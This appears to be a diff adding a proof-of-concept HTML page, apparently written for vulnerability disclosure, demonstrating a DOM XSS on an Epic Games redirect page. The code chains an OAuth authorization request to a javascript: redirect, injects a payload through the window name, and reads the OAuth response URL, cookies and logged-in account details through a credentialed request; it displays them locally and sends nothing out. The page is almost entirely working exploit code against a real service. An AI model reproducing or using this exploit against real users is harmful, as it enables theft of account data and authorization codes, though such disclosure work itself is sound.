@@ -1,0 +1,32 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>PoC 8661: DOM XSS on redirect.epicgames.com</title>
+<h1>PoC: DOM XSS on redirect.epicgames.com</h1>
+<p>Demonstrates that the redirect notice on redirect.epicgames.com runs a javascript: destination. Click Open, then click "Continue to external website" in the window that opens. The script only shows its results in that window. It sends nothing to this site.</p>
+<button id="go" style="font-size:24px;padding:20px">Open</button>
+<script>
+function payload() {
+  alert(document.domain);
+  document.body.style.cssText = 'background:#fff;color:#000;font:15px monospace;padding:16px';
+  var pre = document.body.appendChild(document.createElement('pre'));
+  pre.style.cssText = 'white-space:pre-wrap;word-break:break-all';
+  var log = function (t) { pre.textContent += t + '\n\n'; };
+  log('script origin: ' + window.origin);
+  log('OAuth response URL read by the script: ' + location.href);
+  log('document.cookie: ' + document.cookie);
+  var q = 'query{Account{myAccount{id displayName email country isLoggedIn}}}';
+  fetch('https://store.epicgames.com/graphql', {
+    method: 'POST', credentials: 'include',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ query: q })
+  }).then(function (r) {
+    return r.text().then(function (b) { log('store.epicgames.com/graphql -> HTTP ' + r.status + ', response.type ' + r.type + '\n' + b); });
+  }).catch(function (e) { log('fetch error: ' + e); });
+}
+var inner = 'https://redirect.epicgames.com/%5Blocale%5D.html?redirectTo=' + encodeURIComponent('javascript:name');
+var u = 'https://www.epicgames.com/id/authorize?client_id=864c1b1601e94b4081a2c026ec10c2d5&response_type=code&prompt=none&state=poc8661&redirect_uri=' + encodeURIComponent(inner);
+document.getElementById('go').onclick = function () {
+  window.open(u, '<body><script>(' + payload + ')()<\/script>');
+};
+</script>
